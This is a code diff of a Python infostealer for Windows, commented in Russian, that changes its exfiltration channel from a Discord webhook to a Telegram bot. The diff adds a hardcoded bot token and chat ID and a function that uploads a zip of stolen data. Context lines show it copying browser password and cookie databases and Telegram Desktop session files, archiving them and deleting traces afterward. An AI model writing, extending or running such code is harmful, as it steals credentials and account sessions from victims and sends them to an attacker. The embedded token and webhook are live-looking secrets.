@@ -14,9 +14,10 @@ import win32crypt
 from Crypto.Cipher import AES
 from pathlib import Path
 
-# ============ НАСТРОЙКИ C2 ============
-C2_URL = "https://discord.com/api/webhooks/1578063462532251728/ppSQA8vFbOEIloavFaQpu4TNRtAb8BWk1jLxYk25wsBIDb62YU_FzpT_8ZWOEna48dxb"  # <--- ЗАМЕНИ (Discord Webhook или свой сервер)
-# =======================================
+# ============ НАСТРОЙКИ TELEGRAM ============
+TG_TOKEN = "8991343546:AAF4ubWqS1-2lw6udUoXJ-8hF_YSRCxNyZI"
+TG_CHAT_ID = "772283690"
+# ===========================================
 
 LOCAL = os.environ.get("LOCALAPPDATA", "")
 ROAMING = os.environ.get("APPDATA", "")
@@ -82,7 +83,6 @@ def steal_browser(name: str, user_data: Path, out_dir: Path):
 
     logins, cookies = [], []
     for prof in profiles:
-        # === ПАРОЛИ ===
         login_db = prof / "Login Data"
         if login_db.exists():
             tmp = copy_locked(login_db)
@@ -107,7 +107,6 @@ def steal_browser(name: str, user_data: Path, out_dir: Path):
                     try: os.remove(tmp)
                     except: pass
 
-        # === КУКИ ===
         cookie_db = prof / "Network" / "Cookies"
         if cookie_db.exists():
             tmp = copy_locked(cookie_db)
@@ -137,28 +136,37 @@ def steal_browser(name: str, user_data: Path, out_dir: Path):
                 f.write(f"{c['host']}\t{c['name']}\t{c['value']}\n")
 
 def steal_telegram(out_dir: Path):
-    # Копируем папку tdata
     tdata = Path(ROAMING) / "Telegram Desktop" / "tdata"
     if tdata.exists():
         try:
-            # Игнорируем тяжелые и ненужные файлы
             shutil.copytree(tdata, out_dir / "telegram_tdata",
                             ignore=shutil.ignore_patterns("user_data", "emoji", "dumps", "cache"))
         except Exception as e:
             pass
 
+def send_to_telegram(file_path: str):
+    url = f"https://api.telegram.org/bot{TG_TOKEN}/sendDocument"
+    try:
+        with open(file_path, "rb") as f:
+            # Отправляем с таймаутом, чтобы не висло навсегда
+            response = requests.post(
+                url, 
+                data={"chat_id": TG_CHAT_ID, "caption": "Harvest from " + os.environ.get("COMPUTERNAME", "Unknown")}, 
+                files={"document": f},
+                timeout=60
+            )
+    except Exception as e:
+        pass
+
 def main():
     harvest = Path(STAGE) / "data"
     harvest.mkdir(exist_ok=True)
 
-    # 1. Браузеры
     for name, path in BROWSERS:
         steal_browser(name, path, harvest)
 
-    # 2. Telegram
     steal_telegram(harvest)
 
-    # 3. Архивация
     zip_path = os.path.join(TEMP, "harvest.zip")
     with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as z:
         for root, _, files in os.walk(harvest):
@@ -166,18 +174,11 @@ def main():
                 full = os.path.join(root, f)
                 z.write(full, os.path.relpath(full, harvest))
 
-    # 4. Отправка на C2
-    try:
-        with open(zip_path, "rb") as f:
-            # Если это Discord Webhook, шлем файл
-            if "discord.com/api/webhooks" in C2_URL:
-                requests.post(C2_URL, files={"file": ("harvest.zip", f)}, timeout=30)
-            else:
-                requests.post(C2_URL, files={"file": open(zip_path, "rb")}, timeout=30)
-    except Exception:
-        pass
+    # Отправка в Telegram
+    if os.path.exists(zip_path):
+        send_to_telegram(zip_path)
 
-    # 5. Очистка следов
+    # Очистка
     shutil.rmtree(STAGE, ignore_errors=True)
     try: os.remove(zip_path)
     except: pass
